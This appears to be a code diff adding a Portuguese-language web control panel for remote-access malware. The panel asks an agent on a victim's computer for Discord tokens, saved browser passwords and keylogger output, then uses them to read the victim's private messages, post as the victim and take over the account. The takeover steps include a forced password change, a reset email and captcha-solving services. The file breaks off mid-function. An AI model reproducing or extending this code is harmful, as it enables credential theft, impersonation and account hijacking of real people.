@@ -1,0 +1,857 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>2Players — Login Discord</title>
+<style>
+:root{color-scheme:dark}
+*{box-sizing:border-box}
+body{margin:0;height:100vh;display:flex;flex-direction:column;background:#080a0f;color:#e9edf5;
+  font:13px/1.45 system-ui,"Segoe UI",Inter,sans-serif}
+a{color:#8ab4ff}
+button{cursor:pointer;font:inherit;border:1px solid rgba(255,255,255,.14);
+  background:rgba(255,255,255,.05);color:#e9edf5;border-radius:8px;padding:6px 11px}
+button:hover{background:rgba(255,255,255,.1)}
+button.primary{background:linear-gradient(145deg,#5865f2,#4752c4);border-color:#5865f2;font-weight:600}
+button.ghost{background:transparent}
+input,textarea{font:inherit;color:#e9edf5;background:#11151d;border:1px solid rgba(255,255,255,.12);
+  border-radius:8px;padding:8px 10px;width:100%;outline:none}
+input:focus,textarea:focus{border-color:#5865f2}
+
+header{display:flex;align-items:center;gap:12px;padding:10px 14px;border-bottom:1px solid rgba(255,255,255,.08);
+  background:#0b0e14}
+.brand{display:flex;align-items:center;gap:9px;font-weight:700;letter-spacing:.04em}
+.mark{width:26px;height:26px;border-radius:8px;display:grid;place-items:center;font-size:11px;font-weight:800;
+  background:linear-gradient(145deg,#60a5fa,#3b82f6 55%,#1d4ed8);box-shadow:0 6px 18px rgba(59,130,246,.4)}
+.who{color:#93a0b5;font-size:12px}
+.spacer{flex:1}
+.tag{font-size:11px;padding:2px 8px;border-radius:999px;border:1px solid rgba(255,255,255,.14);color:#9fb0c8}
+.tag.ok{color:#6ee7a0;border-color:rgba(110,231,160,.4)}
+.tag.err{color:#ff8b8b;border-color:rgba(255,139,139,.4)}
+
+main{flex:1;display:grid;grid-template-columns:290px 1fr;min-height:0}
+aside{border-right:1px solid rgba(255,255,255,.08);display:flex;flex-direction:column;min-height:0;background:#0a0d13}
+.card{padding:12px 14px;border-bottom:1px solid rgba(255,255,255,.06)}
+.me{display:flex;gap:10px;align-items:center}
+.me img{width:44px;height:44px;border-radius:50%;background:#1b2130}
+.me .nm{font-weight:700}
+.me .id{font-size:11px;color:#8b97ab;font-variant-numeric:tabular-nums}
+.lists{overflow:auto;flex:1;min-height:0}
+.section-title{font-size:10.5px;letter-spacing:.16em;text-transform:uppercase;color:#5d6779;padding:12px 14px 6px}
+.row{display:flex;gap:9px;align-items:center;padding:6px 14px;cursor:pointer;border-left:2px solid transparent}
+.row:hover{background:rgba(255,255,255,.05)}
+.row.on{background:rgba(88,101,242,.14);border-left-color:#5865f2}
+.row img{width:26px;height:26px;border-radius:50%;background:#1b2130;flex:0 0 auto}
+.row .av{width:26px;height:26px;border-radius:8px;display:grid;place-items:center;background:#1b2130;
+  font-size:11px;font-weight:700;color:#9fb0c8;flex:0 0 auto}
+.row .nm{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+
+section{display:flex;flex-direction:column;min-height:0}
+.chan{display:flex;align-items:center;gap:10px;padding:9px 16px;border-bottom:1px solid rgba(255,255,255,.08)}
+.chan b{font-weight:700}
+.msgs{flex:1;overflow:auto;padding:12px 16px;display:flex;flex-direction:column;gap:10px}
+.msg{display:flex;gap:10px}
+.msg img{width:32px;height:32px;border-radius:50%;background:#1b2130;flex:0 0 auto}
+.msg .body{min-width:0}
+.msg .head{font-weight:700;font-size:12.5px}
+.msg .head span{font-weight:400;color:#6d7b91;font-size:11px;margin-left:6px}
+.msg .txt{white-space:pre-wrap;word-break:break-word}
+.composer{display:flex;gap:8px;padding:11px 16px;border-top:1px solid rgba(255,255,255,.08)}
+.empty{color:#6d7b91;padding:26px 16px}
+.tokenbar{display:flex;gap:8px;align-items:center;padding:8px 14px;border-bottom:1px solid rgba(255,255,255,.06);
+  background:#0b0e14;font-size:11.5px;color:#93a0b5}
+.tokenbar code{font-family:ui-monospace,Consolas,monospace;font-size:11px;color:#c7d2e5;
+  background:#11151d;padding:3px 7px;border-radius:5px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;
+  max-width:520px}
+#toast{position:fixed;left:50%;bottom:18px;transform:translateX(-50%);padding:9px 16px;border-radius:10px;
+  background:#141a24;border:1px solid rgba(255,255,255,.14);opacity:0;transition:opacity .18s;pointer-events:none}
+#toast.on{opacity:1}
+
+/* overlays */
+.sheet{position:fixed;inset:0;background:rgba(4,6,10,.72);display:none;align-items:center;justify-content:center;
+  padding:24px;z-index:50;backdrop-filter:blur(3px)}
+.sheet.on{display:flex}
+.win{width:min(760px,100%);max-height:88vh;display:flex;flex-direction:column;background:#0b0e14;
+  border:1px solid rgba(255,255,255,.12);border-radius:16px;box-shadow:0 30px 80px rgba(0,0,0,.6);overflow:hidden}
+.win header{display:flex;align-items:center;gap:10px;padding:12px 16px;border-bottom:1px solid rgba(255,255,255,.08)}
+.win header .right{margin-left:auto;display:flex;gap:8px}
+.win .body{padding:14px 16px;overflow:auto;display:flex;flex-direction:column;gap:10px}
+.hint{font-size:12px;color:#8b97ab;line-height:1.5}
+.line{display:flex;gap:8px;align-items:center}
+.line>span{width:96px;flex:0 0 auto;font-size:12px;color:#8b97ab}
+.line code,.line input,.line select{flex:1;font-family:ui-monospace,Consolas,monospace;font-size:12px}
+.line select{width:120px;flex:0 0 auto}
+.listbox{max-height:180px;overflow:auto;border:1px solid rgba(255,255,255,.08);border-radius:8px}
+.listbox .row{border-left:0;padding:5px 10px;font-family:ui-monospace,Consolas,monospace;font-size:11.5px}
+pre{margin:0;padding:10px 12px;background:#070a0f;border:1px solid rgba(255,255,255,.08);border-radius:8px;
+  font-family:ui-monospace,Consolas,monospace;font-size:11.5px;color:#c7d2e5;max-height:260px;overflow:auto;white-space:pre-wrap}
+.danger{background:linear-gradient(145deg,#b91c1c,#7f1d1d);border-color:#b91c1c}
+</style>
+</head>
+<body>
+
+<header>
+  <div class="brand"><div class="mark">2P</div> Login Discord</div>
+  <div class="who" id="clientName">—</div>
+  <div class="spacer"></div>
+  <span class="tag" id="statusTag">sem token</span>
+  <button id="btnFetch" class="primary">Buscar token no alvo</button>
+  <button id="btnOwn" class="ghost">Assumir conta</button>
+  <button id="btnApi" class="ghost">API</button>
+  <button id="btnAgain" class="ghost">Revalidar</button>
+  <button id="btnClose" class="ghost">Fechar</button>
+</header>
+
+<div class="tokenbar">
+  <span>token</span>
+  <code id="tokenView">—</code>
+  <button id="btnShow" class="ghost">mostrar</button>
+  <button id="btnCopy" class="ghost">copiar</button>
+  <div class="spacer"></div>
+  <span id="tokenInfo"></span>
+</div>
+
+<main>
+  <aside>
+    <div class="card me" id="meCard" style="display:none">
+      <img id="meAvatar" alt="">
+      <div>
+        <div class="nm" id="meName">—</div>
+        <div class="id" id="meId">—</div>
+        <div class="id" id="meFlags"></div>
+      </div>
+    </div>
+    <div class="lists">
+      <div class="section-title">Tokens encontrados</div>
+      <div id="tokenList"></div>
+      <div class="section-title">Servidores</div>
+      <div id="guilds"></div>
+      <div class="section-title">Mensagens diretas</div>
+      <div id="dms"></div>
+    </div>
+  </aside>
+
+  <section>
+    <div class="chan"><b id="chanName">nenhum canal</b><div class="spacer"></div><span class="tag" id="chanTag"></span></div>
+    <div class="msgs" id="msgs"><div class="empty">Escolha um servidor ou uma conversa.</div></div>
+    <div class="composer">
+      <input id="input" placeholder="escreva como a conta do alvo e envie" disabled>
+      <button id="btnSend" class="primary" disabled>Enviar</button>
+    </div>
+  </section>
+</main>
+
+<div id="toast"></div>
+
+<!-- assumir conta -->
+<div class="sheet" id="ownSheet">
+  <div class="win">
+    <header><b>Assumir conta</b><span class="tag" id="ownTag">—</span>
+      <div class="right"><button id="ownClose">fechar</button></div></header>
+    <div class="body">
+      <div class="hint">Trocar a senha exige a <b>senha atual</b> — o Discord recusa com 401
+        sem ela. As senhas salvas do navegador no alvo são a fonte mais rápida.
+        Se a conta tiver 2FA ligado, o e-mail de reset não basta.</div>
+
+      <div class="line"><span>email</span><code id="ownEmail">—</code></div>
+      <div class="line"><span>2FA</span><code id="ownMfa">—</code></div>
+      <button id="ownReset" class="ghost">1. Disparar email de reset de senha</button>
+      <button id="ownBrowser" class="ghost">Abrir discord.com no Chrome (login manual)</button>
+      <div class="hint" id="ownResetInfo">O link vai para o email acima. Use se você tiver
+        acesso à caixa (senha salva, cookie de webmail ou keylog).</div>
+
+      <hr style="border:0;border-top:1px solid rgba(255,255,255,.08);width:100%">
+      <button id="ownFetchCreds">2. Buscar senhas salvas no alvo</button>
+      <div class="listbox" id="ownCreds"><div class="row" style="color:#6d7b91">nenhuma senha carregada</div></div>
+
+      <div class="line"><span>senha atual</span><input id="ownCurrent" placeholder="candidata do alvo">
+        <button id="ownUseCred" class="ghost">usar a selecionada</button></div>
+      <div class="line"><span>nova senha</span><input id="ownNew">
+        <button id="ownGen" class="ghost">gerar</button></div>
+      <div class="line"><span>captcha</span><input id="ownCaptcha" placeholder="captcha_key do hCaptcha (opcional)">
+        <button id="ownSolve" class="ghost">como obter</button></div>
+      <button id="ownDo" class="danger">3. Trocar a senha agora</button>
+      <pre id="ownLog">sem tentativas ainda</pre>
+    </div>
+  </div>
+</div>
+
+<!-- api livre -->
+<div class="sheet" id="apiSheet">
+  <div class="win">
+    <header><b>API do Discord</b><span class="tag">o token atual</span>
+      <div class="right"><button id="apiClose">fechar</button></div></header>
+    <div class="body">
+      <div class="hint">Acesso total ao que o token permite: perfil, servidores, cargos,
+        mensagens, convites, amigos, bloqueios. Tudo o que a conta pode fazer na web, aqui.</div>
+      <div class="line">
+        <select id="apiMethod">
+          <option>GET</option><option>POST</option><option>PATCH</option><option>DELETE</option><option>PUT</option>
+        </select>
+        <input id="apiPath" placeholder="/users/@me">
+      </div>
+      <textarea id="apiBody" rows="4" placeholder='{"bio":"texto"}'></textarea>
+      <button id="apiSend" class="primary">Enviar</button>
+      <pre id="apiOut">—</pre>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ---------------------------------------------------------------- base */
+const $ = (id) => document.getElementById(id);
+const params = new URLSearchParams(location.search);
+const CLIENT = params.get('client') || '';
+const PANEL_TOKEN = params.get('token') || localStorage.getItem('twoplayers_token') || '';
+
+const q = (p) => PANEL_TOKEN ? p + (p.includes('?') ? '&' : '?') + 'token=' + encodeURIComponent(PANEL_TOKEN) : p;
+
+async function api(path, method = 'GET', data = null) {
+  const options = { method, headers: {} };
+  if (data !== null) {
+    options.body = JSON.stringify(data);
+    options.headers['Content-Type'] = 'application/json';
+  }
+  const response = await fetch(q(path), options);
+  const type = response.headers.get('content-type') || '';
+  if (type.includes('json')) return response.json();
+  return { ok: response.ok, text: await response.text() };
+}
+
+function toast(message, kind = '') {
+  const el = $('toast');
+  el.textContent = message;
+  el.style.borderColor = kind === 'err' ? 'rgba(255,139,139,.5)'
+    : kind === 'ok' ? 'rgba(110,231,160,.5)' : 'rgba(255,255,255,.14)';
+  el.classList.add('on');
+  clearTimeout(toast._t);
+  toast._t = setTimeout(() => el.classList.remove('on'), 3200);
+}
+
+function setStatus(text, kind = '') {
+  const tag = $('statusTag');
+  tag.textContent = text;
+  tag.className = 'tag' + (kind ? ' ' + kind : '');
+}
+
+/* ---------------------------------------------------------------- estado */
+const state = {
+  token: '',
+  tokens: [],
+  results: [],
+  user: null,
+  guilds: [],
+  dms: [],
+  channel: null,
+  messages: [],
+  timer: null,
+};
+
+/* ---------------------------------------------------------------- agente */
+// mesmo caminho do painel: enfileira o comando, o agente busca no proximo
+// heartbeat (2 s), o resultado volta por /api/client/result
+async function fetchTokensFromAgent() {
+  setStatus('pedindo token...');
+  const queued = await api('/api/client/command', 'POST', {
+    client: CLIENT,
+    type: 'discord_token',
+    payload: {},
+  });
+  if (!queued || !queued.queued) {
+    setStatus('alvo offline', 'err');
+    toast('o alvo precisa estar online para entregar o token', 'err');
+    return [];
+  }
+  const deadline = Date.now() + 45000;
+  while (Date.now() < deadline) {
+    await new Promise((r) => setTimeout(r, 800));
+    const res = await api('/api/client/result?id=' + encodeURIComponent(queued.request_id));
+    if (!res || res.pending) continue;
+    if (Array.isArray(res.tokens)) return res.tokens.map((row) => row.token).filter(Boolean);
+    if (res.ok === false) {
+      if (String(res.error || '').includes('unknown command')) {
+        setStatus('agente antigo', 'err');
+        toast('esse alvo ainda roda o agente antigo: mande o FINALIZAD0.exe novo para ele', 'err');
+      } else {
+        toast('o alvo respondeu erro na leitura', 'err');
+      }
+      return [];
+    }
+    return [];
+  }
+  setStatus('sem resposta', 'err');
+  toast('o alvo nao respondeu em 45 s', 'err');
+  return [];
+}
+
+/* ---------------------------------------------------------------- discord */
+async function dc(path, method = 'GET', body = null) {
+  const res = await api('/api/discord/req', 'POST', {
+    token: state.token, method, path, body,
+  });
+  if (!res) return { ok: false, status: 0, data: null };
+  let data = null;
+  try { data = res.body ? JSON.parse(res.body) : null; } catch { data = null; }
+  return { ok: res.ok, status: res.status, data, retry_after: res.retry_after || 0 };
+}
+
+async function validate(token) {
+  const res = await api('/api/discord/req', 'POST', {
+    token, method: 'GET', path: '/users/@me',
+  });
+  let data = null;
+  try { data = res.body ? JSON.parse(res.body) : null; } catch { data = null; }
+  return { ok: res.ok, status: res.status, data };
+}
+
+async function useToken(token, profile) {
+  state.token = token;
+  $('tokenView').textContent = token;
+  const me = profile ? { ok: true, status: 200, data: profile } : await validate(token);
+  if (!me.ok) {
+    setStatus('token invalido (' + me.status + ')', 'err');
+    state.user = null;
+    $('meCard').style.display = 'none';
+    return false;
+  }
+  state.user = me.data;
+  renderUser();
+  setStatus('conectado', 'ok');
+  await api('/api/discord/token', 'POST', { client: CLIENT, token });
+  await loadGuilds();
+  await loadDms();
+  renderTokenList();
+  return true;
+}
+
+// lista de tudo que foi capturado, com veredito do Discord em cada um: um
+// token de sessao encerrada aparece como 401 em vez de sumir sem explicacao
+function renderTokenList() {
+  const box = $('tokenList');
+  if (!box) return;
+  box.innerHTML = '';
+  if (!state.results.length) {
+    box.innerHTML = '<div class="row"><div class="nm" style="color:#6d7b91">nenhum token</div></div>';
+    return;
+  }
+  for (const entry of state.results) {
+    const row = document.createElement('div');
+    row.className = 'row' + (entry.token === state.token ? ' on' : '');
+    const av = document.createElement('div');
+    av.className = 'av';
+    av.textContent = entry.ok ? 'OK' : String(entry.status || '?');
+    av.style.color = entry.ok ? '#6ee7a0' : '#ff8b8b';
+    row.appendChild(av);
+    const nm = document.createElement('div');
+    nm.className = 'nm';
+    const who = entry.user ? (entry.user.global_name || entry.user.username) : '';
+    nm.textContent = mask(entry.token) + (who ? ' · ' + who : '');
+    row.appendChild(nm);
+    row.onclick = async () => {
+      if (entry.ok) {
+        await useToken(entry.token, entry.user);
+        toast('conta aberta: ' + (entry.user.global_name || entry.user.username), 'ok');
+      } else {
+        toast('o Discord recusou este token (' + entry.status + ')', 'err');
+      }
+    };
+    box.appendChild(row);
+  }
+}
+
+/* ---------------------------------------------------------------- render */
+function avatarUrl(id, hash, size = 64) {
+  if (hash) return `https://cdn.discordapp.com/avatars/${id}/${hash}.png?size=${size}`;
+  const n = Number(BigInt(id) % 5n);
+  return `https://cdn.discordapp.com/embed/avatars/${n}.png`;
+}
+
+function renderUser() {
+  const user = state.user;
+  if (!user) return;
+  $('meCard').style.display = '';
+  $('meAvatar').src = avatarUrl(user.id, user.avatar, 64);
+  const tag = user.discriminator && user.discriminator !== '0'
+    ? user.username + '#' + user.discriminator
+    : (user.global_name || user.username);
+  $('meName').textContent = tag;
+  $('meId').textContent = user.id;
+  const flags = [];
+  if (user.email) flags.push('email');
+  if (user.phone) flags.push('telefone');
+  if (user.mfa_enabled) flags.push('2FA');
+  if (user.verified) flags.push('verificado');
+  if (user.premium_type) flags.push('nitro');
+  $('meFlags').textContent = flags.join(' · ');
+  $('tokenInfo').textContent = 'conta ' + tag + ' · ' + state.tokens.length + ' token(s) encontrados';
+  document.title = '2Players — ' + tag;
+}
+
+async function loadGuilds() {
+  const res = await dc('/users/@me/guilds');
+  if (!res.ok || !Array.isArray(res.data)) return;
+  state.guilds = res.data;
+  const box = $('guilds');
+  box.innerHTML = '';
+  for (const guild of state.guilds) {
+    const row = document.createElement('div');
+    row.className = 'row';
+    row.dataset.guild = guild.id;
+    if (guild.icon) {
+      const img = document.createElement('img');
+      img.src = `https://cdn.discordapp.com/icons/${guild.id}/${guild.icon}.png?size=32`;
+      row.appendChild(img);
+    } else {
+      const av = document.createElement('div');
+      av.className = 'av';
+      av.textContent = (guild.name || '?').slice(0, 1).toUpperCase();
+      row.appendChild(av);
+    }
+    const nm = document.createElement('div');
+    nm.className = 'nm';
+    nm.textContent = guild.name || guild.id;
+    row.appendChild(nm);
+    row.onclick = () => openGuild(guild);
+    box.appendChild(row);
+  }
+}
+
+async function loadDms() {
+  const res = await dc('/users/@me/channels');
+  if (!res.ok || !Array.isArray(res.data)) return;
+  state.dms = res.data.filter((row) => row.type === 1 || row.type === 3);
+  const box = $('dms');
+  box.innerHTML = '';
+  for (const dm of state.dms.slice(0, 40)) {
+    const other = (dm.recipients && dm.recipients[0]) || {};
+    const row = document.createElement('div');
+    row.className = 'row';
+    const img = document.createElement('img');
+    img.src = avatarUrl(other.id || dm.id, other.avatar, 32);
+    row.appendChild(img);
+    const nm = document.createElement('div');
+    nm.className = 'nm';
+    nm.textContent = other.global_name || other.username ||
+      (dm.type === 3 ? 'grupo' : dm.id);
+    row.appendChild(nm);
+    row.onclick = () => openChannel(dm.id, nm.textContent);
+    box.appendChild(row);
+  }
+}
+
+async function openGuild(guild) {
+  document.querySelectorAll('.row').forEach((row) => row.classList.remove('on'));
+  const res = await dc('/guilds/' + guild.id + '/channels');
+  if (!res.ok || !Array.isArray(res.data)) {
+    toast('sem acesso aos canais desse servidor', 'err');
+    return;
+  }
+  const texts = res.data.filter((row) => row.type === 0 || row.type === 5);
+  texts.sort((a, b) => (a.position || 0) - (b.position || 0));
+  if (!texts.length) {
+    toast('servidor sem canal de texto', 'err');
+    return;
+  }
+  // lista de canais no lugar das DMs
+  const box = $('dms');
+  box.innerHTML = '';
+  const title = document.querySelectorAll('.section-title')[1];
+  if (title) title.textContent = guild.name || 'canais';
+  for (const channel of texts) {
+    const row = document.createElement('div');
+    row.className = 'row';
+    const av = document.createElement('div');
+    av.className = 'av';
+    av.textContent = '#';
+    row.appendChild(av);
+    const nm = document.createElement('div');
+    nm.className = 'nm';
+    nm.textContent = channel.name;
+    row.appendChild(nm);
+    row.onclick = () => openChannel(channel.id, channel.name);
+    box.appendChild(row);
+  }
+}
+
+async function openChannel(channelId, name) {
+  state.channel = { id: channelId, name };
+  $('chanName').textContent = (name || channelId);
+  $('input').disabled = false;
+  $('btnSend').disabled = false;
+  await refreshMessages();
+  clearInterval(state.timer);
+  state.timer = setInterval(refreshMessages, 5000);
+}
+
+async function refreshMessages() {
+  if (!state.channel) return;
+  const res = await dc('/channels/' + state.channel.id + '/messages?limit=50');
+  if (res.status === 429) {
+    toast('Discord pediu para esperar ' + Math.ceil(res.retry_after || 1) + 's', 'err');
+    return;
+  }
+  if (!res.ok || !Array.isArray(res.data)) {
+    $('chanTag').textContent = 'sem acesso (' + res.status + ')';
+    return;
+  }
+  $('chanTag').textContent = 'ao vivo';
+  state.messages = res.data;
+  renderMessages();
+}
+
+function renderMessages() {
+  const box = $('msgs');
+  box.innerHTML = '';
+  if (!state.messages.length) {
+    box.innerHTML = '<div class="empty">sem mensagens.</div>';
+    return;
+  }
+  const ordered = state.messages.slice().reverse();
+  for (const msg of ordered) {
+    const row = document.createElement('div');
+    row.className = 'msg';
+    const author = msg.author || {};
+    const img = document.createElement('img');
+    img.src = avatarUrl(author.id || '0', author.avatar, 32);
+    row.appendChild(img);
+    const body = document.createElement('div');
+    body.className = 'body';
+    const head = document.createElement('div');
+    head.className = 'head';
+    head.textContent = author.global_name || author.username || '?';
+    const when = document.createElement('span');
+    when.textContent = new Date(msg.timestamp).toLocaleString('pt-BR');
+    head.appendChild(when);
+    body.appendChild(head);
+    const text = document.createElement('div');
+    text.className = 'txt';
+    text.textContent = msg.content || (msg.attachments && msg.attachments.length
+      ? '[' + msg.attachments.length + ' anexo(s)]' : '');
+    body.appendChild(text);
+    row.appendChild(body);
+    box.appendChild(row);
+  }
+  box.scrollTop = box.scrollHeight;
+}
+
+async function send() {
+  const input = $('input');
+  const content = input.value.trim();
+  if (!content || !state.channel) return;
+  input.value = '';
+  const res = await dc('/channels/' + state.channel.id + '/messages', 'POST', { content });
+  if (res.status === 429) {
+    toast('limite do Discord: espere ' + Math.ceil(res.retry_after || 1) + 's', 'err');
+    input.value = content;
+    return;
+  }
+  if (!res.ok) {
+    toast('nao enviou (' + res.status + ')', 'err');
+    input.value = content;
+    return;
+  }
+  await refreshMessages();
+}
+
+/* ---------------------------------------------------------------- fluxo */
+async function connect(fresh) {
+  $('btnFetch').disabled = true;
+  $('btnAgain').disabled = true;
+  try {
+    let tokens = state.tokens;
+    if (fresh || !tokens.length) tokens = await fetchTokensFromAgent();
+
+    let all = tokens.slice();
+    if (!fresh) {
+      const cached = await api('/api/discord/token?client=' + encodeURIComponent(CLIENT));
+      if (cached && cached.token) all.push(cached.token);
+    }
+    // tira repetido mantendo a ordem
+    all = all.filter((token, index) => token && all.indexOf(token) === index);
+    state.tokens = all;
+
+    if (!all.length) {
+      setStatus('nenhum token encontrado', 'err');
+      toast('o alvo nao tem token do Discord (cliente fechado ou nunca logado)', 'err');
+      $('tokenView').textContent = '—';
+      return;
+    }
+
+    setStatus('validando ' + all.length + ' token(s)...');
+    state.results = [];
+    let opened = false;
+    for (const token of all) {
+      const check = await validate(token);
+      state.results.push({ token, ok: check.ok, status: check.status, user: check.data });
+      if (check.ok && !opened) {
+        opened = true;
+        await useToken(token, check.data);
+        toast('conta aberta: ' + (check.data.global_name || check.data.username), 'ok');
+      }
+    }
+    renderTokenList();
+    if (opened) return;
+
+    // nenhum valido: mostra o primeiro cru para o operador ver o motivo
+    state.token = all[0];
+    $('tokenView').textContent = all[0];
+    $('meCard').style.display = 'none';
+    const statuses = state.results.map((row) => row.status).join('/');
+    setStatus(all.length + ' token(s), nenhum valido', 'err');
+    $('tokenInfo').textContent = 'o Discord recusou: ' + statuses +
+      ' — sessao encerrada no alvo (renove logando no cliente e buscando de novo)';
+  } catch (error) {
+    setStatus('erro', 'err');
+    toast(String(error.message || error), 'err');
+  } finally {
+    $('btnFetch').disabled = false;
+    $('btnAgain').disabled = false;
+  }
+}
+
+$('btnFetch').onclick = () => connect(true);
+$('btnAgain').onclick = () => {
+  const token = state.token;
+  if (!token) return connect(true);
+  return useToken(token).then((ok) => {
+    if (!ok) toast('token recusado pelo Discord', 'err');
+  });
+};
+$('btnClose').onclick = () => window.close();
+$('btnCopy').onclick = async () => {
+  if (!state.token) return;
+  try {
+    await navigator.clipboard.writeText(state.token);
+    toast('token copiado', 'ok');
+  } catch {
+    toast('nao deu para copiar', 'err');
+  }
+};
+$('btnShow').onclick = () => {
+  const view = $('tokenView');
+  const full = view.dataset.full === '1';
+  if (full) {
+    view.textContent = state.token ? mask(state.token) : '—';
+    view.dataset.full = '0';
+    $('btnShow').textContent = 'mostrar';
+  } else {
+    view.textContent = state.token || '—';
+    view.dataset.full = '1';
+    $('btnShow').textContent = 'esconder';
+  }
+};
+$('btnSend').onclick = send;
+$('input').addEventListener('keydown', (event) => {
+  if (event.key === 'Enter') send();
+});
+
+function mask(token) {
+  if (!token) return '—';
+  if (token.length <= 18) return '•'.repeat(token.length);
+  return token.slice(0, 10) + '•'.repeat(Math.min(24, token.length - 16)) + token.slice(-6);
+}
+
+/* ------------------------------------------------ assumir conta / api */
+async function runAgent(type, payload = {}, timeoutMs = 45000) {
+  const queued = await api('/api/client/command', 'POST', { client: CLIENT, type, payload });
+  if (!queued || !queued.queued) return { ok: false, error: 'alvo offline' };
+  const deadline = Date.now() + timeoutMs;
+  while (Date.now() < deadline) {
+    await new Promise((resolve) => setTimeout(resolve, 700));
+    const res = await api('/api/client/result?id=' + encodeURIComponent(queued.request_id));
+    if (!res || res.pending) continue;
+    return res;
+  }
+  return { ok: false, error: 'sem resposta do alvo' };
+}
+
+function ownLog(text) { $('ownLog').textContent = text; }
+
+function generatePassword() {
+  const alphabet = 'ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz23456789!@#$%&*';
+  const bytes = new Uint8Array(22);
+  window.crypto.getRandomValues(bytes);
+  let out = '';
+  for (const byte of bytes) out += alphabet[byte % alphabet.length];
+  return out;
+}
+
+function openOwn() {
+  if (!state.user) { toast('abra a conta primeiro (Buscar token no alvo)', 'err'); return; }
+  $('ownEmail').textContent = state.user.email || '(nao exposto)';
+  $('ownMfa').textContent = state.user.mfa_enabled ? 'LIGADO' : 'desligado';
+  $('ownTag').textContent = state.user.global_name || state.user.username || '';
+  if (!$('ownNew').value) $('ownNew').value = generatePassword();
+  $('ownSheet').classList.add('on');
+}
+
+$('btnOwn').onclick = openOwn;
+$('btnApi').onclick = () => {
+  if (!state.token) { toast('sem token: abra a conta primeiro', 'err'); return; }
+  $('apiSheet').classList.add('on');
+};
+$('ownClose').onclick = () => $('ownSheet').classList.remove('on');
+$('apiClose').onclick = () => $('apiSheet').classList.remove('on');
+$('ownGen').onclick = () => { $('ownNew').value = generatePassword(); };
+$('ownSolve').onclick = () => {
+  ownLog('COMO OBTER UM captcha_key\n\n' +
+    '1. O Discord exige hCaptcha no sitekey a9b5fb07-92ff-493f-86fe-352a2803b3df, dominio discord.com.\n' +
+    '2. Em um servico de captcha (capsolver, 2captcha, anti-captcha): crie a tarefa\n' +
+    '   HCaptchaTaskProxyless com siteKey a9b5fb07-92ff-493f-86fe-352a2803b3df e pageUrl https://discord.com.\n' +
+    '3. O servico devolve uma string (P1_... ou similar). Cole no campo captcha.\n' +
+    '4. O captcha vale poucos minutos: resolva e clique em "Trocar a senha agora" na sequencia.\n\n' +
+    'Sem servico: abra discord.com no seu navegador logado na conta e troque a senha por la,\n' +
+    'resolvendo o captcha na mao. O painel nao tem como resolver captcha sozinho.');
+};
+$('ownBrowser').onclick = async () => {
+  if (!state.token) { toast('sem token', 'err'); return; }
+  ownLog('abrindo o Chrome em discord.com...');
+  const res = await api('/api/discord/browser', 'POST', { token: state.token });
+  ownLog('navegador: ' + (res.ok ? 'aberto' : 'falhou') + '\n' + (res.error || '') +
+    (res.fallback ? '\n\ncole no console de discord.com:\n' + res.fallback : ''));
+};
+$('ownUseCred').onclick = () => {
+  if (!state.credPick) { toast('clique numa senha da lista primeiro', 'err'); return; }
+  $('ownCurrent').value = state.credPick.password;
+};
+
+$('ownReset').onclick = async () => {
+  const email = state.user && state.user.email;
+  if (!email) { toast('a conta nao expos email', 'err'); return; }
+  $('ownResetInfo').textContent = 'pedindo ao Discord...';
+  const res = await dc('/auth/forgot', 'POST', { login: email });
+  if (res.ok) {
+    $('ownResetInfo').textContent =
+      'Discord aceitou (HTTP ' + res.status + ') e enviou o link para ' + email +
+      '. O metodo informado foi ' + JSON.stringify(res.data) + '.';
+    toast('email de reset enviado', 'ok');
+  } else {
+    $('ownResetInfo').textContent = 'Discord recusou: ' + res.status + ' ' + JSON.stringify(res.data);
+    toast('reset recusado', 'err');
+  }
+};
+
+$('ownFetchCreds').onclick = async () => {
+  $('ownCreds').innerHTML = '<div class="row" style="color:#6d7b91">lendo o alvo...</div>';
+  const res = await runAgent('cred_candidates');
+  if (!res || res.ok !== true) {
+    $('ownCreds').innerHTML = '<div class="row" style="color:#ff8b8b">' +
+      ((res && (res.error || res.message)) || 'falhou') + '</div>';
+    return;
+  }
+  const entries = res.entries || [];
+  const box = $('ownCreds');
+  box.innerHTML = '';
+  if (!entries.length) {
+    box.innerHTML = '<div class="row" style="color:#6d7b91">nenhuma senha salva — rode o collect no alvo primeiro</div>';
+  }
+  for (const entry of entries) {
+    const row = document.createElement('div');
+    row.className = 'row';
+    row.textContent = (entry.origin || '?') + '  |  ' + (entry.user || '?') + '  |  ' + mask(entry.password);
+    row.onclick = () => {
+      document.querySelectorAll('#ownCreds .row').forEach((el) => el.classList.remove('on'));
+      row.classList.add('on');
+      state.credPick = entry;
+      $('ownCurrent').value = entry.password;
+      toast('candidata selecionada', 'ok');
+    };
+    box.appendChild(row);
+  }
+  if (res.keylog_tail && res.keylog_tail.length) {
+    ownLog('--- rabo do keylog (olhe com o olho) ---\n' + res.keylog_tail.slice(-40).join('\n'));
+  }
+};
+
+$('ownDo').onclick = async () => {
+  const current = $('ownCurrent').value.trim();
+  const next = $('ownNew').value.trim();
+  if (!current || !next) { toast('preencha a senha atual e a nova', 'err'); return; }
+  if (next.length < 8) { toast('a nova senha precisa de 8+ caracteres', 'err'); return; }
+  const who = state.user.global_name || state.user.username || 'conta';
+  const ok = window.confirm(
+    'Trocar a senha de ' + who + '?\n\n' +
+    '- todas as sessoes do alvo caem\n' +
+    '- o token atual deixa de valer\n' +
+    '- se der certo, o Discord devolve um token novo e ele e salvo aqui'
+  );
+  if (!ok) return;
+  ownLog('tentando...');
+  const payload = { password: current, new_password: next };
+  const captcha = $('ownCaptcha').value.trim();
+  if (captcha) payload.captcha_key = captcha;
+  const res = await dc('/users/@me', 'PATCH', payload);
+  if (res.status === 200) {
+    const token = res.data && res.data.token ? res.data.token : '';
+    if (token) {
+      state.token = token;
+      $('tokenView').textContent = token;
+      await api('/api/discord/token', 'POST', { client: CLIENT, token });
+      ownLog('SENHA TROCADA.\n\nnova senha: ' + next +
+        '\ntoken novo salvo (' + token.length + ' chars).\n' +
+        'A conta e sua: entre com a nova senha e continue por aqui com o token novo.');
+    } else {
+      ownLog('SENHA TROCADA.\nnova senha: ' + next +
+        '\n(o Discord nao devolveu token; use "Buscar token no alvo")');
+    }
+    toast('senha trocada', 'ok');
